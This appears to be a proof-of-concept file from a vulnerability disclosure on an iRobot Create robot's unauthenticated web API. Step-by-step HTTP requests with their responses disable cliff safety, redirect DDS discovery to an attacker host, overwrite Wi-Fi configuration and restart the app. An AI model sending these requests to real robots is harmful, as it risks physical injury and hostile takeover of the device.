@@ -1,0 +1,86 @@
+[Context] The web server on TCP/80 has no authentication. The client address used below
+          is outside the robot's local USB/SoftAP subnets, i.e. the vendor's own
+          "must be connected via USB or SOFT AP" check treats it as non-local.
+
+[Step 0] Control: the endpoints the vendor does protect reject the same client.
+POST /api/reboot HTTP/1.1
+Host: <robot>
+Content-Length: 0
+
+-> HTTP/1.1 403 Forbidden
+   {"error":"Reboot failed: must be connected via USB or SOFT AP"}
+
+POST /api/power-down HTTP/1.1
+Host: <robot>
+Content-Length: 0
+
+-> HTTP/1.1 403 Forbidden
+   {"error":"Power down failed: must be connected via USB or SOFT AP"}
+
+[Step 1] Disable the cliff protection and raise the maximum speed.
+         (safety_override "full": no cliff safety, max speed 0.306 -> 0.46 m/s)
+POST /ros-config-save-params HTTP/1.1
+Host: <robot>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 73
+Connection: close
+
+yaml=motion_control%3A%0A++ros__parameters%3A%0A++++safety_override%3A+%22full%22
+
+-> HTTP/1.1 200 OK
+   /opt/irobot/persistent/opt/irobot/data/bbk/create-params.yaml now contains:
+   motion_control:
+     ros__parameters:
+       safety_override: "full"
+
+[Step 2] Point the robot's Fast DDS discovery server at an attacker-controlled host
+         and move it to another ROS domain/namespace.
+POST /ros-config-save-main HTTP/1.1
+Host: <robot>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 122
+Connection: close
+
+ros_domain_id=9&ros_namespace=%2Fpwn&rmw_implementation=rmw_fastrtps_cpp&fast_discovery_server_enabled=on&fast_discovery_server_value=203.0.113.10%3A11811
+
+-> HTTP/1.1 200 OK
+   /opt/irobot/persistent/opt/irobot/data/bbk/maincfg now contains:
+   ROS_DOMAIN_ID=9
+   ROS_NAMESPACE=/pwn
+   RMW_IMPLEMENTATION=rmw_fastrtps_cpp
+   FAST_DISCOVERY_ENABLED=true
+   FAST_DISCOVERY_VALUE=203.0.113.10:11811
+
+[Step 3] Override the wpa_supplicant configuration (persistent).
+POST /wpa-supp-override-save HTTP/1.1
+Host: <robot>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 33
+Connection: close
+
+config=network%3D%7Bssid%3D%22PWN%22%7D
+
+-> HTTP/1.1 200 OK
+   /opt/irobot/persistent/opt/irobot/data/bbk/user_wpa_supplicant.conf now contains:
+   network={ssid="PWN"}
+
+[Step 4] Restart the robot application (the init script is executed).
+POST /api/restart-app HTTP/1.1
+Host: <robot>
+Content-Length: 0
+Connection: close
+
+-> HTTP/1.1 200 OK
+   {"status":"Restarting application."}
+   Server-side: /etc/init.d/create-platform.init stop
+                /etc/init.d/create-platform.init start
+
+[Step 5] Other unauthenticated state-changing routes, same client:
+POST /api/restart-ntpd  -> 200 {"status":"Restarting ntpd."}
+POST /api/identify      -> 200 {"status":"Robot identified."}
+POST /api/set-datetime  -> 200 (system clock)
+POST /name-action-change (hostname / Bluetooth name)
+POST /wifi-action-change (SSID / passphrase / country, drives /usr/bin/provision)
+
+[Note] /firmware-update-ws is unauthenticated as well; the signature policy defect that
+       makes it exploitable is documented separately in 01-firmware-update-signature-bypass.
